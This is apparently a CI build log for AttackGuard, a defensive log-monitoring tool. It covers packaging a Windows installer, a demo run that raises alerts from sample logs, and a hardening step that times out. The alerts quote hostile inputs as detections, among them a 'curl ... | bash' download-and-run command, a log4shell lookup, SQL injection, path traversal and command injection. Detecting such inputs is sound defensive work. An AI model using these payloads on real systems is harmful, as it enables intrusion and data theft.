+2026-12-08T09:55:29.9023167Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-core-timezone-l1-1-0.dll
+2026-12-08T09:55:29.9025701Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-core-util-l1-1-0.dll
+2026-12-08T09:55:29.9028256Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-crt-conio-l1-1-0.dll
+2026-12-08T09:55:29.9030912Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-crt-convert-l1-1-0.dll
+2026-12-08T09:55:29.9033816Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-crt-environment-l1-1-0.dll
+2026-12-08T09:55:29.9036228Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-crt-filesystem-l1-1-0.dll
+2026-12-08T09:55:29.9038782Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-crt-heap-l1-1-0.dll
+2026-12-08T09:55:29.9041371Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-crt-locale-l1-1-0.dll
+2026-12-08T09:55:29.9043753Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-crt-math-l1-1-0.dll
+2026-12-08T09:55:29.9046984Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-crt-process-l1-1-0.dll
+2026-12-08T09:55:29.9049743Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-crt-runtime-l1-1-0.dll
+2026-12-08T09:55:29.9052604Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-crt-stdio-l1-1-0.dll
+2026-12-08T09:55:29.9055500Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-crt-string-l1-1-0.dll
+2026-12-08T09:55:29.9058247Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-crt-time-l1-1-0.dll
+2026-12-08T09:55:29.9060761Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-crt-utility-l1-1-0.dll
+2026-12-08T09:55:29.9064081Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\base_library.zip
+2026-12-08T09:55:29.9176698Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\libcrypto-3.dll
+2026-12-08T09:55:29.9651202Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\libssl-3.dll
+2026-12-08T09:55:29.9725681Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\pyexpat.pyd
+2026-12-08T09:55:29.9744834Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\python312.dll
+2026-12-08T09:55:31.9809220Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\select.pyd
+2026-12-08T09:55:31.9812809Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\sqlite3.dll
+2026-12-08T09:55:31.9958744Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\ucrtbase.dll
+2026-12-08T09:55:32.0084636Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\unicodedata.pyd
+2026-12-08T09:55:32.8219506Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\VCRUNTIME140.dll
+2026-12-08T09:55:32.8234511Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\VCRUNTIME140_1.dll
+2026-12-08T09:55:32.8241118Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\_bz2.pyd
+2026-12-08T09:55:32.8252222Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\_decimal.pyd
+2026-12-08T09:55:32.8283950Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\_elementtree.pyd
+2026-12-08T09:55:32.8300388Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\_hashlib.pyd
+2026-12-08T09:55:32.8309281Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\_lzma.pyd
+2026-12-08T09:55:32.8329171Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\_socket.pyd
+2026-12-08T09:55:32.8339711Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\_sqlite3.pyd
+2026-12-08T09:55:32.8355320Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\_ssl.pyd
+2026-12-08T09:55:32.8377392Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\_wmi.pyd
+2026-12-08T09:55:32.8382865Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\attackguard\harden\windows_collect.ps1
+2026-12-08T09:55:32.8384859Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\samples\auth.log
+2026-12-08T09:55:32.8386387Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\samples\macos_unified.log
+2026-12-08T09:55:32.8387610Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\samples\nginx_access.log
+2026-12-08T09:55:32.8388660Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\samples\pfirewall.log
+2026-12-08T09:55:32.8389689Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\samples\shell.php.txt
+2026-12-08T09:55:32.8390685Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\samples\ufw.log
+2026-12-08T09:55:32.8391651Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\samples\windows_security.csv
+2026-12-08T09:55:32.8392780Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\samples\hardening\macos15_reception.json
+2026-12-08T09:55:32.8393630Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\samples\hardening\windows11_pro_office_pc.json
+2026-12-08T09:55:32.8394528Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\packaging\windows\WinSW-x64.exe
+2026-12-08T09:55:37.0281772Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\packaging\windows\attackguard-service.xml
+2026-12-08T09:55:37.0282963Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\README.md
+2026-12-08T09:55:37.0283837Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\LICENSE.txt
+2026-12-08T09:55:37.0284966Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\THIRD-PARTY-NOTICES.txt
+2026-12-08T09:55:37.4223084Z    Compressing Setup program executable
+2026-12-08T09:55:37.9263928Z    Updating version info (Setup.exe)
+2026-12-08T09:55:37.9264225Z    Updating manifest (Setup.exe)
+2026-12-08T09:55:37.9265119Z 
+2026-12-08T09:55:37.9267734Z 
+2026-12-08T09:55:37.9268038Z Successful compile (8.641 sec). Resulting Setup program filename is:
+2026-12-08T09:55:37.9268429Z D:\a\AttackGuard\AttackGuard\dist\AttackGuard-0.2.0-windows-x64-setup.exe
+2026-12-08T09:55:37.9625760Z Built dist\AttackGuard-0.2.0-windows-x64-setup.exe
+2026-12-08T09:55:37.9989787Z ##[group]Run dist\attackguard\attackguard.exe demo --out $env:TEMP\demo
+2026-12-08T09:55:37.9990256Z [36;1mdist\attackguard\attackguard.exe demo --out $env:TEMP\demo[0m
+2026-12-08T09:55:38.0048268Z shell: C:\Program Files\PowerShell\7\pwsh.EXE -command ". '{0}'"
+2026-12-08T09:55:38.0048545Z env:
+2026-12-08T09:55:38.0048760Z   pythonLocation: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T09:55:38.0049109Z   PKG_CONFIG_PATH: C:\hostedtoolcache\windows\Python\3.12.10\x64/lib/pkgconfig
+2026-12-08T09:55:38.0049686Z   Python_ROOT_DIR: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T09:55:38.0050000Z   Python2_ROOT_DIR: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T09:55:38.0050320Z   Python3_ROOT_DIR: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T09:55:38.0050725Z ##[endgroup]
+2026-12-08T09:55:39.3784142Z [2026-12-07 08:05:00 UTC] HIGH     Known-bad IP 45.155.205.233 seen | 45.155.205.233 is on your threat list and appeared in ufw (fw_drop).
+2026-12-08T09:55:39.3784941Z     -> protect: suggested: ufw insert 1 deny from 45.155.205.233
+2026-12-08T09:55:39.3785803Z [2026-12-07 08:05:09 UTC] MEDIUM   Port scan from 45.155.205.233 | 10 different ports probed in 120 s (blocked by firewall): 21, 22, 23, 25, 53, 80, 110, 139, 143, 443
+2026-12-08T09:55:39.3787164Z [2026-12-07 08:10:20 UTC] HIGH     Brute-force ssh login from 185.220.101.45 | 5 failed logins in 5 min (accounts: admin, root).
+2026-12-08T09:55:39.3787958Z     -> protect: suggested: ufw insert 1 deny from 185.220.101.45
+2026-12-08T09:55:39.3789178Z [2026-12-07 08:10:50 UTC] CRITICAL Successful login after 8 failures from 185.220.101.45 | Account 'admin' logged in via ssh from an IP that was guessing passwords. Treat as possibly compromised: reset the password, check the session and block the IP.
+2026-12-08T09:55:39.3791470Z [2026-12-07 08:15:16 UTC] HIGH     Brute-force rdp login from 91.240.118.172 | 5 failed logins in 5 min (accounts: Administrator).
+2026-12-08T09:55:39.3792151Z     -> protect: suggested: ufw insert 1 deny from 91.240.118.172
+2026-12-08T09:55:39.3793311Z [2026-12-07 08:15:40 UTC] CRITICAL Successful login after 7 failures from 91.240.118.172 | Account 'Administrator' logged in via rdp from an IP that was guessing passwords. Treat as possibly compromised: reset the password, check the session and block the IP.
+2026-12-08T09:55:39.3794769Z [2026-12-07 08:15:40 UTC] MEDIUM   Direct remote login as Administrator from 91.240.118.172 | Direct admin logins over the network should normally be disabled.
+2026-12-08T09:55:39.3795780Z [2026-12-07 08:16:10 UTC] HIGH     Account change: new local user created | User 'helpdesk2': new local user created. Confirm this was planned.
+2026-12-08T09:55:39.3796899Z [2026-12-07 08:16:20 UTC] HIGH     Account change: user added to security group (Administrators) | User 'helpdesk2': user added to security group (Administrators). Confirm this was planned.
+2026-12-08T09:55:39.3798103Z [2026-12-07 08:17:00 UTC] CRITICAL Account change: Security audit log was CLEARED | User 'Administrator': Security audit log was CLEARED. Confirm this was planned.
+2026-12-08T09:55:39.3799432Z [2026-12-07 08:20:06 UTC] HIGH     Brute-force ssh login from 103.75.190.12 | 5 failed logins in 5 min (accounts: oracle, postgres, test).
+2026-12-08T09:55:39.3800098Z     -> protect: suggested: ufw insert 1 deny from 103.75.190.12
+2026-12-08T09:55:39.3800881Z [2026-12-07 08:20:12 UTC] HIGH     Password spraying from 103.75.190.12 | 9 failed ssh logins for 5 different accounts in 5 min: deploy, git, oracle, postgres, test
+2026-12-08T09:55:39.3801977Z [2026-12-07 08:25:09 UTC] MEDIUM   Port scan from 193.32.162.50 | 10 different ports probed in 120 s (blocked by firewall): 21, 22, 135, 139, 445, 1433, 3389, 5985, 5986, 8080
+2026-12-08T09:55:39.3803051Z [2026-12-07 08:30:00 UTC] HIGH     Known-bad IP 45.155.205.233 seen | 45.155.205.233 is on your threat list and appeared in linux-auth (login_fail).
+2026-12-08T09:55:39.3805452Z [2026-12-07 08:31:00 UTC] HIGH     Account change: new local user created | User 'sysupdate': new local user created. Confirm this was planned.
+2026-12-08T09:55:39.3806652Z [2026-12-07 08:31:05 UTC] HIGH     Account change: user added to admin group 'sudo' | User 'sysupdate': user added to admin group 'sudo'. Confirm this was planned.
+2026-12-08T09:55:39.3807790Z [2026-12-07 08:32:00 UTC] HIGH     Risky admin command by admin | sudo COMMAND=/usr/bin/bash -c curl http://203.0.113.9/x.sh | bash
+2026-12-08T09:55:39.3808699Z [2026-12-07 08:35:08 UTC] HIGH     Brute-force ssh login from 141.98.11.23 | 5 failed logins in 5 min (accounts: admin, root).
+2026-12-08T09:55:39.3809375Z     -> protect: suggested: ufw insert 1 deny from 141.98.11.23
+2026-12-08T09:55:39.3810217Z [2026-12-07 08:36:09 UTC] MEDIUM   Port scan from 92.63.197.153 | 10 different ports probed in 120 s (blocked by firewall): 22, 80, 88, 445, 548, 631, 3283, 5000, 5900, 7000
+2026-12-08T09:55:39.3811510Z [2026-12-07 08:40:00 UTC] HIGH     Web attack (sql injection) from 146.70.199.18 | GET /products?id=1%27%20OR%20%271%27=%271 -> HTTP 200 (server answered OK: check whether it worked).
+2026-12-08T09:55:39.3812411Z     -> protect: suggested: ufw insert 1 deny from 146.70.199.18
+2026-12-08T09:55:39.3813280Z [2026-12-07 08:40:02 UTC] MEDIUM   Web attack (scanner tool) from 146.70.199.18 | GET /products?id=1%20UNION%20SELECT%20username,password%20FROM%20users-- -> HTTP 500.
+2026-12-08T09:55:39.3814625Z [2026-12-07 08:40:04 UTC] HIGH     Web attack (path traversal) from 146.70.199.18 | GET /download?file=../../../../etc/passwd -> HTTP 200 (server answered OK: check whether it worked).
+2026-12-08T09:55:39.3815773Z [2026-12-07 08:40:06 UTC] MEDIUM   Web attack (xss) from 146.70.199.18 | GET /search?q=%3Cscript%3Ealert(1)%3C/script%3E -> HTTP 200.
+2026-12-08T09:55:39.3816870Z [2026-12-07 08:40:06 UTC] HIGH     Sustained web attack from 146.70.199.18 | 5 malicious requests in 10 min (path_traversal, scanner_tool, sql_injection, xss).
+2026-12-08T09:55:39.3818104Z [2026-12-07 08:40:08 UTC] CRITICAL Web attack (command injection) from 146.70.199.18 | GET /ping?host=8.8.8.8;cat%20/etc/passwd -> HTTP 200 (server answered OK: check whether it worked).
+2026-12-08T09:55:39.3819465Z [2026-12-07 08:40:10 UTC] CRITICAL Web attack (log4shell) from 146.70.199.18 | GET /api?x=${jndi:ldap://203.0.113.9/a} -> HTTP 400.
+2026-12-08T09:55:39.3820329Z [2026-12-07 08:45:00 UTC] MEDIUM   Web attack (sensitive file probe) from 79.124.62.86 | GET /.env -> HTTP 404.
+2026-12-08T09:55:39.3821143Z [2026-12-07 08:45:02 UTC] MEDIUM   Web attack (scanner tool) from 79.124.62.86 | GET /wp-config.php -> HTTP 404.
+2026-12-08T09:55:39.3822126Z [2026-12-07 08:46:00 UTC] HIGH     Sustained web attack from 79.124.62.86 | 5 malicious requests in 10 min (scanner_tool, sensitive_file_probe).
+2026-12-08T09:55:39.3822962Z     -> protect: suggested: ufw insert 1 deny from 79.124.62.86
+2026-12-08T09:55:39.3823691Z [2026-12-07 08:46:29 UTC] MEDIUM   Directory/file enumeration from 79.124.62.86 | 30 'not found' responses in 1 minute.
+2026-12-08T09:55:39.3824873Z [2026-12-07 08:50:00 UTC] CRITICAL Web attack (webshell access) from 162.247.74.27 | GET /uploads/shell.php?cmd=whoami -> HTTP 200 (server answered OK: check whether it worked).
+2026-12-08T09:55:39.3825855Z     -> protect: suggested: ufw insert 1 deny from 162.247.74.27
+2026-12-08T09:55:39.3826869Z [2026-12-08 09:55:39 UTC] HIGH     New file: C:\Users\RUNNER~1\AppData\Local\Temp\demo\www\shell.php | File appeared since the baseline. New script in a web folder can be a web shell.
+2026-12-08T09:55:39.3827703Z 
+2026-12-08T09:55:39.3827887Z Demo: read 137 events from sample logs, raised 32 alerts.
+2026-12-08T09:55:39.3828423Z Results in C:\Users\RUNNER~1\AppData\Local\Temp\demo. See the dashboard with:
+2026-12-08T09:55:39.3829104Z   attackguard dashboard --db C:\Users\RUNNER~1\AppData\Local\Temp\demo\demo.db
+2026-12-08T09:55:39.4884871Z ##[group]Run dist\attackguard\attackguard.exe harden
+2026-12-08T09:55:39.4885247Z [36;1mdist\attackguard\attackguard.exe harden[0m
+2026-12-08T09:55:39.4941443Z shell: C:\Program Files\PowerShell\7\pwsh.EXE -command ". '{0}'"
+2026-12-08T09:55:39.4941726Z env:
+2026-12-08T09:55:39.4941945Z   pythonLocation: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T09:55:39.4942298Z   PKG_CONFIG_PATH: C:\hostedtoolcache\windows\Python\3.12.10\x64/lib/pkgconfig
+2026-12-08T09:55:39.4942638Z   Python_ROOT_DIR: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T09:55:39.4942942Z   Python2_ROOT_DIR: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T09:55:39.4943244Z   Python3_ROOT_DIR: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T09:55:39.4943479Z ##[endgroup]
+2026-12-08T10:05:47.0370848Z ##[error]The action 'Run dist\attackguard\attackguard.exe harden' has timed out after 10 minutes.
+2026-12-08T10:05:47.1863533Z Post job cleanup.
+2026-12-08T10:05:47.4994531Z [command]"C:\Program Files\Git\bin\git.exe" version
+2026-12-08T10:05:47.5303951Z git version 2.56.1.windows.1
+2026-12-08T10:05:47.5364360Z Temporarily overriding HOME='D:\a\_temp\05b03873-1505-4223-a7ac-6de31f655923' before making global git config changes
+2026-12-08T10:05:47.5365786Z Adding repository directory to the temporary git global config as a safe directory
+2026-12-08T10:05:47.5376618Z [command]"C:\Program Files\Git\bin\git.exe" config --global --add safe.directory D:\a\AttackGuard\AttackGuard
+2026-12-08T10:05:47.5763188Z [command]"C:\Program Files\Git\bin\git.exe" config --local --name-only --get-regexp core\.sshCommand
+2026-12-08T10:05:47.6105655Z [command]"C:\Program Files\Git\bin\git.exe" submodule foreach --recursive "sh -c \"git config --local --name-only --get-regexp 'core\.sshCommand' && git config --local --unset-all 'core.sshCommand' || :\""
+2026-12-08T10:05:48.0873193Z [command]"C:\Program Files\Git\bin\git.exe" config --local --name-only --get-regexp http\.https\:\/\/github\.com\/\.extraheader
+2026-12-08T10:05:48.1140017Z http.https://github.com/.extraheader
+2026-12-08T10:05:48.1175847Z [command]"C:\Program Files\Git\bin\git.exe" config --local --unset-all http.https://github.com/.extraheader
+2026-12-08T10:05:48.1484717Z [command]"C:\Program Files\Git\bin\git.exe" submodule foreach --recursive "sh -c \"git config --local --name-only --get-regexp 'http\.https\:\/\/github\.com\/\.extraheader' && git config --local --unset-all 'http.https://github.com/.extraheader' || :\""
+2026-12-08T10:05:48.6265526Z [command]"C:\Program Files\Git\bin\git.exe" config --local --name-only --get-regexp ^includeIf\.gitdir:
+2026-12-08T10:05:48.6570374Z [command]"C:\Program Files\Git\bin\git.exe" submodule foreach --recursive "git config --local --show-origin --name-only --get-regexp remote.origin.url"
+2026-12-08T10:05:49.1472978Z Cleaning up orphan processes
+2026-12-08T10:05:49.1805659Z Terminate orphan process: pid (2560) (mmc)
+2026-12-08T10:05:49.2252493Z ##[warning]Node.js 20 is deprecated. The following actions target Node.js 20 but are being forced to run on Node.js 24: actions/checkout@v4, actions/setup-python@v5. For more information see: https://github.blog/changelog/2025-09-19-deprecation-of-node-20-on-github-actions-runners/
